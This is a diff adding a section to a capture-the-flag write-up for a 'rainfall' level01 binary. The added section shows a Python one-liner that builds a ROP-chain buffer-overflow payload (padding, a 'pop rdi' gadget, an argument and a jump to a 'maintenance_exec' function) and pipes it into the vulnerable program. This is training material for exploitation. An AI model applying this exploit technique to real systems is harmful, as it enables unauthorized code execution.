@@ -130,6 +130,24 @@ Trying everything again without env, to explore in gdb, i get it:
 env -i bash -c "(python3 injection.py; cat) | /home/level01/ono"
 
 
+Simpler method with ROP chain that we used from level03 and above:
+
+```shell
+level01@rainfall:~$ python3 -c '
+import sys, struct
+p64 = lambda x: struct.pack("<Q", x)
+
+payload  = b"A" * 72
+payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
+payload += p64(0xdeadbeef)
+payload += p64(0x401276)         # maintenance_exec
+
+sys.stdout.buffer.write(payload)' > /tmp/test
+
+(cat /tmp/test ; cat) | ./ono
+```
+
+
 ## Resources
 
 https://www.arsouyes.org/articles/2019/54_Shellcode/
